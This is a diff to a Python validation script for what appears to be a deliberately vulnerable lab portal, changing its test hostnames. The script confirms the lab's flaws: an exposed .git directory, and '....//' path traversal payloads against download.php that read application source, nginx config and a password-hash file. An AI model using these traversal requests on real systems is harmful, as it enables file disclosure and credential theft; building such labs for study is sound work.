@@ -8,7 +8,7 @@ import urllib.parse
 import urllib.request
 
 BASE = os.environ.get("VARIATYPE_BASE", "http://127.0.0.1:18080")
-PORTAL_BASE = os.environ.get("VARIATYPE_PORTAL_BASE", "http://portal.variatype.test:18080")
+PORTAL_BASE = os.environ.get("VARIATYPE_PORTAL_BASE", "http://portal.variatype.ttp:18080")
 jar = http.cookiejar.CookieJar()
 opener = urllib.request.build_opener(urllib.request.HTTPCookieProcessor(jar))
 
@@ -21,14 +21,14 @@ def request(host, path, data=None):
 
 
 for path in ("/", "/services", "/tools/variable-font-generator"):
-    body = request("variatype.test", path)
+    body = request("variatype.ttp", path)
     assert len(body) > 200, path
 
-portal = request("portal.variatype.test", "/")
+portal = request("portal.variatype.ttp", "/")
 assert b"Internal Validation Portal" in portal
-head = request("portal.variatype.test", "/.git/HEAD")
+head = request("portal.variatype.ttp", "/.git/HEAD")
 assert b"ref: refs/heads/master" in head
-ref = request("portal.variatype.test", "/.git/refs/heads/master")
+ref = request("portal.variatype.ttp", "/.git/refs/heads/master")
 assert len(ref.strip()) == 40
 
 with tempfile.TemporaryDirectory(prefix="variatype-portal-git-") as tmp:
@@ -65,11 +65,11 @@ with tempfile.TemporaryDirectory(prefix="variatype-portal-git-") as tmp:
     assert "password_verify($password, $USERS[$username])" in current_index
     assert "hash_equals(" not in current_index
 
-request("portal.variatype.test", "/", {"username": "gitbot", "password": password})
-dashboard = request("portal.variatype.test", "/dashboard.php")
+request("portal.variatype.ttp", "/", {"username": "gitbot", "password": password})
+dashboard = request("portal.variatype.ttp", "/dashboard.php")
 assert b"Welcome" in dashboard and b"gitbot" in dashboard
 assert b"Available deliveries" in dashboard and b"Pending validation" in dashboard
-files_page = request("portal.variatype.test", "/files.php")
+files_page = request("portal.variatype.ttp", "/files.php")
 assert b"Project deliveries" in files_page
 if os.environ.get("EXPECT_GENERATED_DELIVERY") == "1":
     assert b"variabype_" in files_page, "normal generated font delivery disappeared during scheduled validation"
@@ -77,20 +77,20 @@ if os.environ.get("EXPECT_GENERATED_DELIVERY") == "1":
 
 traversal = "....//....//....//....//....//opt/variatype/app.py"
 source = request(
-    "portal.variatype.test",
+    "portal.variatype.ttp",
     "/download.php?" + urllib.parse.urlencode({"f": traversal}),
 )
 assert b"subprocess.run" in source and b"fonttools" in source
 
 nginx_traversal = "....//....//....//....//....//etc/nginx/sites-available/default"
 nginx_config = request(
-    "portal.variatype.test",
+    "portal.variatype.ttp",
     "/download.php?" + urllib.parse.urlencode({"f": nginx_traversal}),
 )
-assert b"root /var/www/portal.variatype.test/public;" in nginx_config
+assert b"root /var/www/portal.variatype.ttp/public;" in nginx_config
 
 portal_hash = request(
-    "portal.variatype.test",
+    "portal.variatype.ttp",
     "/download.php?" + urllib.parse.urlencode({"f": "....//....//....//....//....//etc/variatype/portal-users.php"}),
 )
 assert b"$2y$12$" in portal_hash and password.encode() not in portal_hash
@@ -101,7 +101,7 @@ for hidden_path in (
 ):
     try:
         request(
-            "portal.variatype.test",
+            "portal.variatype.ttp",
             "/download.php?" + urllib.parse.urlencode({"f": hidden_path}),
         )
     except urllib.error.HTTPError as error:
